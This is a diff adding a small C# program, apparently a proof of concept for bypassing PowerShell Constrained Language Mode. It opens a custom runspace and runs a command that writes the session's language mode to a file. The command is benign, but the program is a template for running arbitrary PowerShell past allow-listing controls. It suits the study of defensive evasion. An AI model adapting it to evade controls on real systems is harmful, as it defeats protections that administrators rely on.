@@ -1,0 +1,28 @@
+using System;
+using System.Management.Automation;
+using System.Management.Automation.Runspaces;
+
+namespace Bypass
+{
+    class Program
+    {
+        static void Main(string[] args)
+        {
+            // Create a custom runspace
+            Runspace rs = RunspaceFactory.CreateRunspace();
+            rs.Open();
+
+            // Instantiate a PowerShell object and assign the runspace
+            PowerShell ps = PowerShell.Create();
+            ps.Runspace = rs;
+
+            // Example: Execute a PowerShell command to write the language mode to a file
+            string cmd = "$ExecutionContext.SessionState.LanguageMode | Out-File -FilePath C:\\Tools\\test.txt";
+            ps.AddScript(cmd);
+            ps.Invoke();
+
+            // Close the runspace
+            rs.Close();
+        }
+    }
+}
